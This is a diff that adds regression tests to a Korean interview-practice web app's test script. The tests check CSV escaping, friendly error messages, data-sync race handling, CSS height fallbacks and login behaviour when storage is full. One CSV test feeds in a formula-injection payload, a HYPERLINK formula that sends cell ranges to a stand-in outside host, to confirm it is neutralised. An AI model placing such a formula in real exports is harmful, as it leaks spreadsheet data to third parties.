@@ -3,6 +3,8 @@
 //  [1] 관리자 › AI 사용 기록·지시문 감지 기록: 필터를 빨리 바꾸면 늦게 온 앞 결과가 지금 목록을 덮던 것 → 마지막에 부른 것만 씀 (AiLogAdmin.load·loadGuard)
 //  [2] 관리자 › 음성 용어 '선택한 것 한꺼번에 넣기': 저장에 실패하면 버튼이 '넣는 중…'으로 멈추고 고른 것도 풀리던 것 → 되돌림 (SttAdmin.acceptSel)
 //  [3] 서류(자기소개서·이력서)를 읽는 사이 다른 계정으로 바뀌면 앞 사람 서류가 새 계정에 저장되던 것 → 넣지 않음 (DocBox.upload 등 4곳)
+//  [4]~[14] 스스로 훑어본 점검 (docs/sweep-2026-12-09.md 2·3절)
+//  [15]~[18] 두 번째 훑어보기 (같은 문서 6절): 엑셀 수식 글자, 오류 안내(기능 없음·로그인 끊김·서버 함수), 대화 기록 복사 거절, 화면 높이 dvh 대비
 const vm = require('vm');
 const { readApp, finders, checker } = require('./lib/app');
 const APP = readApp(process.argv[2] || 'index.html'); const L = APP.split('\n');
@@ -251,5 +253,118 @@ const el = () => ({ style: {}, classList: { add() {}, remove() {} }, textContent
 
   console.log('[14] 예전 방식 면접: 인터넷 끊김 표시가 다음 질문으로 넘어가지 않음');
   { const src = fnSrc('function startRecognition(){'); ok(/if\(state\.sttWaitOnline && navigator\.onLine !== false\) state\.sttWaitOnline = false;/.test(src) && src.indexOf('sttWaitOnline = false') < src.indexOf('recognitionShouldRun = true'), '듣기를 시작할 때 인터넷이 연결돼 있으면 끊김 대기를 풂 (끊겨 있으면 그대로 기다림)'); }
+  console.log('[15] 엑셀(CSV) 내보내기: = + - @로 시작하는 글을 수식으로 읽지 않게');
+  { const c = vm.createContext({ String }); vm.runInContext(fnSrc('function csvCell(v){') + '\nthis.cell = csvCell;', c);
+    ok(c.cell('=HYPERLINK("https://x.example/?"&C2:C300,"보기")') === `"'=HYPERLINK(""https://x.example/?""&C2:C300,""보기"")"`, '이름이 =HYPERLINK(…)면 앞에 \' 를 붙여 글로 (따옴표는 예전처럼 두 번)');
+    ok(c.cell('- 분위기 편함\n- 1분 자기소개') === `"'- 분위기 편함\n- 1분 자기소개"`, "'- …'로 시작한 팁도 글로 (예전엔 #NAME?)");
+    ok(c.cell('+82') === "'+82" && c.cell('@me') === "'@me" && c.cell('\tx') === "'\tx", '+ @ 탭도');
+    ok(c.cell(-5) === '-5' && c.cell(0) === '0' && c.cell(72) === '72', '숫자(음수 포함)는 그대로 숫자');
+    ok(c.cell('홍길동') === '홍길동' && c.cell('a,b') === '"a,b"' && c.cell(null) === '' && c.cell('x\ry') === '"x\ry"', '보통 글·쉼표·빈 값은 예전 그대로');
+    ok(/const esc = csvCell;/.test(fnSrc('  exportCsv(){')) && APP.includes('M = this.d.sMap, esc = csvCell;'), '면접 후기·연습기록 엑셀도 같은 칸 만들기를 씀');
+    ok(!APP.includes('return /[",\n]/.test(t)'), '맨 앞 글자를 안 보는 예전 CSV 칸 만들기(따로 만든 것)가 남아 있지 않음');
+  }
+  console.log('[16] 오류 안내: 기능이 아직 없음·로그인 끊김·서버 함수 실패를 알아듣게');
+  { const mk = (admin, online) => { const c = vm.createContext({ String, navigator: { onLine: online !== false }, state: { currentUser: admin ? { isAdmin: true } : { isAdmin: false } } });
+      vm.runInContext(fnSrc('function friendlyErr(e){') + '\nthis.f = friendlyErr;', c); return c.f; };
+    const f = mk(false);
+    ok(f({ message: "Could not find the table 'public.practice_tasks' in the schema cache", code: 'PGRST205' }) === '아직 준비되지 않은 기능이에요. 담당자에게 알려 주세요.', '표가 없으면(SQL 실행 전) "아직 준비되지 않은 기능"');
+    ok(f({ message: 'x', code: '42703' }).startsWith('아직 준비되지') && f({ message: 'relation "x" does not exist' }).startsWith('아직 준비되지') && f({ message: 'Could not find the function public.f(a) in the schema cache', code: 'PGRST202' }).startsWith('아직 준비되지'), '칸·DB 함수가 없을 때도');
+    ok(f({ message: 'Auth session missing!' }).startsWith('로그인이 만료됐어요'), "'Auth session missing!' → 로그인 만료");
+    ok(f({ message: 'Edge Function returned a non-2xx status code' }).startsWith('서버 기능이 지금 응답하지 않아요') && f({ message: 'Failed to send a request to the Edge Function' }).startsWith('서버 기능이'), '서버 함수 실패는 영어 원문 대신 우리말');
+    ok(f({ message: 'Failed to fetch' }).startsWith('인터넷 연결') && f({ message: 'new row violates row-level security policy' }).startsWith('권한이 없어') && f({ message: 'JWT expired' }).startsWith('로그인이 만료') && f({ message: '???' }) === '잠시 후 다시 시도해 주세요.', '예전 안내는 그대로');
+    ok(f({ message: 'Edge Function returned a non-2xx status code' }) && mk(false, false)({ message: 'Edge Function x' }).startsWith('인터넷 연결'), '인터넷이 끊겼으면 인터넷 안내가 먼저');
+    ok(/\(Could not find the table/.test(mk(true)({ message: "Could not find the table 'public.x' in the schema cache" })), '관리자에게는 원문을 짧게 덧붙임 (예전 그대로)');
+  }
+  console.log('[17] 관리자 대화 기록 복사: 거절되면 알림');
+  { const src = fnSrc('function loopCopy(){'); ok(src.includes("showToast('대화 기록을 복사했어요')).catch(()=>showToast('복사하지 못했어요"), '복사가 거절되면 "복사하지 못했어요" (예전엔 아무 말 없음)'); }
+  console.log('[18] 화면 높이(dvh): 모르는 예전 브라우저용 vh를 먼저 둠');
+  { const fs = require('fs'), path = require('path'); const dir = path.join(__dirname, '..', '..', 'css'); const bad = [];
+    for (const f of fs.readdirSync(dir)) { if (!f.endsWith('.css') || f.startsWith('07')) continue;
+      const s = fs.readFileSync(path.join(dir, f), 'utf8').replace(/\/\*[\s\S]*?\*\//g, ''); const re = /([a-z-]+)\s*:\s*([^;{}]*\bdvh[^;{}]*)/g; let m;
+      while ((m = re.exec(s))) { const pre = s.slice(s.lastIndexOf('{', m.index) + 1, m.index); if (!new RegExp('(^|[;{\s])' + m[1] + '\s*:[^;{}]*\d(vh)\b').test(pre)) bad.push(f + ': ' + m[0]); } }
+    ok(bad.length === 0, 'dvh를 쓰는 높이마다 같은 칸에 vh가 먼저 있음' + (bad.length ? ' — 빠진 곳: ' + bad.join(' / ') : ''));
+  }
+  console.log('[19] 연습 준비 자료: 서버 것을 못 읽었으면 덮어쓰지 않고, 늦게 읽히면 합침 (PrepSync)');
+  { const mk = () => { const store = {}, ups = [], reads = [];
+      const localStorage = { get length() { return Object.keys(store).length; }, key: i => Object.keys(store)[i], getItem: k => (k in store ? store[k] : null), setItem: (k, v) => { store[k] = String(v); } };
+      const sb = { from: () => ({ select: () => ({ eq: () => ({ maybeSingle: () => { const d = deferred(); reads.push(d); return d.p; } }) }), upsert: row => { ups.push(JSON.parse(JSON.stringify(row))); return Promise.resolve({ error: c.upErr || null }); } }) };
+      const c = vm.createContext({ console: { warn() {} }, Date, Object, Array, Set, JSON, Promise, String, localStorage, sb, setTimeout: (f, ms) => setTimeout(f, ms / 100), clearTimeout,
+        state: { currentUser: { id: 'u1' } }, StartFlow: { exps: [], s: null } });
+      vm.runInContext(obj('PrepSync') + '\nthis.P = PrepSync;', c); return { c, P: c.P, ups, reads }; };
+    const srv = { experiences: [{ id: 's1', text: '동아리' }, { id: 's2', text: '봉사' }], prep: { a: { q1: { memo: '서버 메모' } } }, profile: { grade: '1', dept: '경영학과', org: '국민은행' } };
+    { const { c, P, ups, reads } = mk();
+      const p1 = P.pull(); reads[0].rej(new Error('Failed to fetch')); await p1; ok(P.loaded && !P.ok, '못 읽으면: 기다리던 화면은 넘어가되(loaded) 읽은 것으로 두지 않음(ok 아님)');
+      c.StartFlow.exps.push({ id: 'e1', text: '새 경험' });
+      const f = P.flush(); await ticks(); reads[1].rej(new Error('Failed to fetch')); const r = await f;
+      ok(ups.length === 0 && r.ok === false && r.local === true && P._dirty, '저장할 때 다시 읽어도 못 읽으면 서버에 쓰지 않음 (예전엔 경험 1개로 서버 30개를 덮어씀)');
+      ok(P.notSaved(r).includes('서버에 저장하지 않았어요') && P.notSaved({ ok: false }).includes('서버에 저장하지 못했어요'), '알림 글');
+      const p3 = P.pull(); reads[2].res({ data: srv, error: null }); await p3; await new Promise(r2 => setTimeout(r2, 40)); await ticks();
+      ok(c.StartFlow.exps.map(e => e.id).join() === 's1,s2,e1', '다시 읽히면 서버 경험 뒤에 이 기기 것을 붙임');
+      ok(ups.length === 1 && ups[0].experiences.map(e => e.id).join() === 's1,s2,e1' && ups[0].profile.dept === '경영학과' && !P._dirty, '미뤄 둔 저장을 그때 함 — 서버 것을 지우지 않음');
+    }
+    { const { c, P, ups, reads } = mk(); P.profile = { grade: '3', dept: '' };
+      const p1 = P.pull(); c.StartFlow.exps.push({ id: 'e9', text: '기다리는 사이 더한 것' }); reads[0].res({ data: srv, error: null }); await p1;
+      ok(c.StartFlow.exps.map(e => e.id).join() === 's1,s2,e9', '늦게 읽혀도 그사이 더한 경험을 버리지 않음 (예전엔 서버 것을 버림)');
+      ok(P.profile.grade === '3' && P.profile.dept === '경영학과' && P.profile.org === '국민은행', '읽기 전에 고친 학년은 남기고, 빈 값은 서버 값으로');
+      c.upErr = { message: 'x' }; const r = await P.flush(); ok(r.ok === false && !r.local && ups.length === 1, '서버 쓰기 오류면 { ok:false } (학년·학과 창이 "저장했어요"를 띄우지 않게)');
+      c.upErr = null; ok((await P.flush()).ok === true, '잘 쓰면 { ok:true }');
+    }
+    { const { c, P, reads } = mk(); const p1 = P.pull(); c.state.currentUser = { id: 'u2' }; reads[0].res({ data: srv, error: null }); await p1;
+      ok(c.StartFlow.exps.length === 0 && !P.ok && !P.loaded, '읽는 사이 계정이 바뀌면 앞 사람 경험을 넣지 않음'); }
+    const sv = fnSrc('  async save(k){');
+    ok((sv.match(/const r = await PrepSync\.flush\(\); if\(r && !r\.ok\) return showToast\(PrepSync\.notSaved\(r\), 'warn'\);/g) || []).length === 2, "학년·학과·기관·직무 저장: 서버에 못 쓰면 '저장했어요' 대신 알림");
+    ok(/if\(!PrepSync\.ok\) await Promise\.race/.test(fnSrc('  async render(quick){')) && /PrepSync\.ok = false; PrepSync\._dirty = false;/.test(fnSrc('function userScopeReset(')), '프로필은 못 읽었으면 다시 읽음 · 계정 바뀌면 ok도 비움');
+  }
+  console.log('[20] 불러오기 실패를 "기록 없음"과 나눔 (홈 요약·성장 화면·답변 노트·면접 후기·승인 요청)');
+  { const hx = fnSrc('function renderHomeExtras(history, isAdmin, expired){');
+    ok(/fg\.hidden = history\.length > 0 \|\| !!state\.historyError;/.test(hx) && /if\(!history\.length && state\.historyError\) box\.innerHTML = '[^']*불러오지 못했어요[^\n]*onclick="renderDashboard\(\)">다시 불러오기/.test(hx) && /else if\(!history\.length\) box\.innerHTML = '<p class="qa-empty">아직 면접 기록이 없어요/.test(hx), "홈: 못 읽었으면 '처음이라면' 안내를 숨기고 요약 칸에 '불러오지 못했어요 · 다시 불러오기'");
+    ok(/if\(line && !all\.length && state\.historyError\) line\.innerHTML = `[^`]*면접 기록을 불러오지 못했어요[^`]*renderDashboard\(\)/.test(fnSrc('async function renderGrowthPage(){')), '성장 화면도 같음 (renderDashboard가 성장 화면을 다시 그림)');
+    // 답변 노트
+    const mkN = (fail) => { const res = (d) => Promise.resolve(d);
+      const sb = { from: t => { const q = { select: () => q, eq: () => q, order: () => q, limit: () => q, in: () => q, then: (a, b) => res(fail.includes(t) ? { data: null, error: { message: 'Failed to fetch' } } : { data: [], error: null }).then(a, b) }; return q; } };
+      const c = vm.createContext({ console, Promise, Object, Array, String, Math, Date, sb, PracticeKit: { uid: () => 'u1' }, Rubric: { detectType: () => 'intro' } });
+      vm.runInContext(obj('AnswerNote') + '\nthis.N = AnswerNote;', c); return c.N; };
+    let N = mkN(['answer_notes']); await N.load(); ok(N.loadErr && N.data, '정해 둔 답을 못 읽으면 loadErr (다른 화면은 예전처럼 data로 계속)');
+    N = mkN(['answer_retries']); await N.load(); ok(!N.loadErr, '다시 답하기 기록 같은 보조 자료만 못 읽으면 예전처럼 보여 줌');
+    N = mkN(['interview_records']); await N.load(); ok(!!N.loadErr, '면접 기록을 못 읽어도 loadErr');
+    ok(/try\{ await this\.load\(\); if\(this\.loadErr\) throw this\.loadErr; \}catch\(e\)\{ this\.data = null;[^\n]*노트를 불러오지 못했어요\. \$\{escapeHtml\(friendlyErr\(e\)\)\}/.test(APP.slice(APP.indexOf('const AnswerNote = {'), APP.indexOf('const AnswerNote = {') + 9000)), '노트 화면: 빈 노트 대신 "불러오지 못했어요" (다음에 다시 읽게 data 비움)');
+    // 면접 후기 · 승인 요청
+    const mkL = (name, fail) => { const sb = { from: () => { const q = { select: () => q, eq: () => q, order: () => q, limit: () => Promise.resolve(fail ? { data: null, error: { message: 'Failed to fetch' } } : { data: [], error: null }) }; return q; } };
+      const c = vm.createContext({ console: { warn() {} }, Promise, sb, state: { currentUser: { id: 'u1' } } }); vm.runInContext(obj(name) + '\nthis.X = ' + name + ';', c); return c.X; };
+    let X = mkL('RealReport', true); X.isUser = () => true; await X.load(); ok(X.err === true && X.mine.length === 0, '면접 후기: 못 읽으면 err');
+    X = mkL('RealReport', false); X.isUser = () => true; await X.load(); ok(X.err === false, '읽으면 err 풀림');
+    ok(APP.includes("this.err ? '<p class=\"rr-dr-empty\">남긴 질문을 불러오지 못했어요."), "남긴 질문 칸: 못 읽은 것과 '아직 없어요'를 나눔");
+    X = mkL('Approval', true); await X.load(); ok(X.err === true && X.last === null, '승인 요청: 못 읽으면 err');
+    ok(/if\(note && this\.err && !r\) note\.textContent = '보낸 요청을 불러오지 못했어요[^']*이미 보냈다면 다시 보내지 않아도 돼요/.test(APP.slice(APP.indexOf('const Approval = {'), APP.indexOf('const Approval = {') + 6000)), '승인 화면: 이미 보냈다면 다시 보내지 않아도 된다고 알림');
+  }
+  console.log('[21] 학생·교직원 화면: 영어 오류 원문 대신 우리말 (errText·friendlyErr)');
+  { const c = vm.createContext({ String, navigator: { onLine: true }, state: { currentUser: { isAdmin: false } } });
+    vm.runInContext(fnSrc('function friendlyErr(e){') + '\n' + fnSrc('function errText(e){') + '\nthis.t = errText;', c);
+    ok(c.t(new Error('AI 사용 횟수를 다 썼어요')) === 'AI 사용 횟수를 다 썼어요' && c.t(new Error('new row violates row-level security policy')).startsWith('권한이 없어') && c.t(new Error('Failed to fetch')).startsWith('인터넷 연결') && c.t(null) === '잠시 후 다시 시도해 주세요.', '앱이 만든 우리말은 그대로, 영어 원문은 우리말 안내로');
+    const gone = ["'불러오지 못했어요: ' + r.error.message", '메모를 불러오지 못했어요: ${escapeHtml(r.error.message)}', '의견을 불러오지 못했어요: ${escapeHtml(fb.error.message)}', '공지를 불러오지 못했어요: ${escapeHtml(nt.error.message)}', '기록을 불러오지 못했어요: ${escapeHtml(r.error.message)}', "(r && r.error && r.error.message) || '인터넷 연결을 확인해 주세요'",
+      '답변 기록을 불러오지 못했습니다: ${escapeHtml(error.message)}', "'활동 기록을 불러오지 못했습니다: '+error.message", "'저장하지 못했어요. ' + (e && e.message || '')", "'파일 내용을 읽지 못했어요: '+(err.message||err)", '불러오지 못했습니다: ${escapeHtml(error.message)}',
+      "'다시 채점하지 못했어요. ' + (e.message || e)", "showToast(e.message || '맞춰 보지 못했어요'", "showToast(e.message || 'AI가 답하지 못했어요'", "다시 열어 주세요. (${escapeHtml(e.message || e)})", "escapeHtml(e.message || 'AI가 답하지 못했어요')", "기관 목록을 불러오지 못했어요. (${escapeHtml(e.message || e)})", "질문을 불러오지 못했어요. (${escapeHtml(error.message)})", "showToast(String(e.message || e), 'warn')"];
+    const left = gone.filter(g => APP.includes(g)); ok(left.length === 0, '학교 관리·학생 화면 23곳에 영어 원문을 그대로 띄우던 줄이 남지 않음' + (left.length ? ' — 남은 것: ' + left.join(' / ') : ''));
+    ok(!APP.includes("(${escapeHtml(this.d.errs.join(' · '))}). supabase/clone/007~010 적용을 확인해 주세요.</p>") && APP.includes("${state.currentUser && state.currentUser.isAdmin ? '(' + escapeHtml(this.d.errs.join(' · ')) + ') supabase/clone/007~010 적용을 확인해 주세요.' : '인터넷 연결을 확인한 뒤 다시 열어 주세요."), '학교 관리: 개발자용 SQL 안내는 관리자에게만, 교직원에게는 무엇을 못 읽었는지만');
+  }
+  console.log('[22] 로그인: 저장 공간이 가득 차 오류가 나도 버튼이 멈추지 않음 (handleLogin·LoginStore)');
+  { const run = async (throws, after) => { const store = { 'zp_ibq_used:a:1': 'x', 'zp_univq_recent_a': 'x', 'zp_pz_miss': '{}', 'stenotalk_pending_rec_a': 'KEEP', 'stenotalk_iv_draft_a': 'KEEP', 'stenotalk_pnotes_a': 'KEEP', 'zp_prep_a_x': 'KEEP', 'zp_rc_mytpl:a': 'KEEP' };
+      const localStorage = { get length() { return Object.keys(store).length; }, key: i => Object.keys(store)[i], removeItem: k => { delete store[k]; } };
+      const els = { 'login-id': { value: 'a@b.c', focus() {} }, 'login-pw': { value: 'pw', focus() {} }, 'btn-login': { textContent: '로그인', disabled: false } };
+      const alerts = []; let n = 0;
+      const sb = { auth: { signInWithPassword: async () => { const t = throws[n++]; if (t) throw t; return after; } } };
+      const c = vm.createContext({ console: { warn() {}, error() {} }, Promise, String, localStorage, sb, document: { getElementById: id => els[id] || null }, LoginId: { toEmail: s => s },
+        showLoginAlert: (a, b) => alerts.push([a, b]), hideLoginAlert() {}, authErrorMessage: () => '이메일 또는 비밀번호가 맞지 않아요', friendlyErr: e => '우리말:' + e.message, state: {} });
+      vm.runInContext(obj('LoginStore') + '\n' + fnSrc('async function handleLogin(){') + '\nthis.go = handleLogin;', c);
+      await c.go(); return { els, alerts, store, n }; };
+    const Q = () => Object.assign(new Error('The quota has been exceeded.'), { name: 'QuotaExceededError', code: 22 });
+    let r = await run([Q(), Q()]);
+    ok(r.els['btn-login'].textContent === '로그인' && !r.els['btn-login'].disabled && /저장 공간이 가득 차/.test(r.alerts[0][0]) && r.n === 2, "저장 공간이 차면: 작은 기록 정리 뒤 한 번 더 → 그래도 안 되면 안내, 버튼은 '로그인'으로 (예전엔 '로그인 중…'에서 멈춤)");
+    ok(Object.keys(r.store).filter(k => r.store[k] === 'KEEP').length === 5 && !('zp_ibq_used:a:1' in r.store) && !('zp_univq_recent_a' in r.store) && !('zp_pz_miss' in r.store), '지운 것은 다시 만들어지는 작은 기록뿐 — 못 올린 면접 기록·이어하기 답변·메모·내 문장은 남김');
+    r = await run([Q()], { data: null, error: { message: 'Invalid login credentials' } });
+    ok(r.n === 2 && r.alerts[0][0] === '이메일 또는 비밀번호가 맞지 않아요' && !r.els['btn-login'].disabled, '정리 뒤 다시 하면 보통 로그인 흐름으로 이어짐');
+    r = await run([new TypeError('Failed to fetch')]);
+    ok(r.n === 1 && r.alerts[0][0] === '로그인하지 못했어요.' && r.alerts[0][1] === '우리말:Failed to fetch' && !r.els['btn-login'].disabled, '다른 오류가 던져져도 버튼이 풀리고 우리말 안내 (저장 공간 아니면 정리하지 않음)');
+  }
   done();
 })().catch(e => { console.error(e); process.exit(1); });
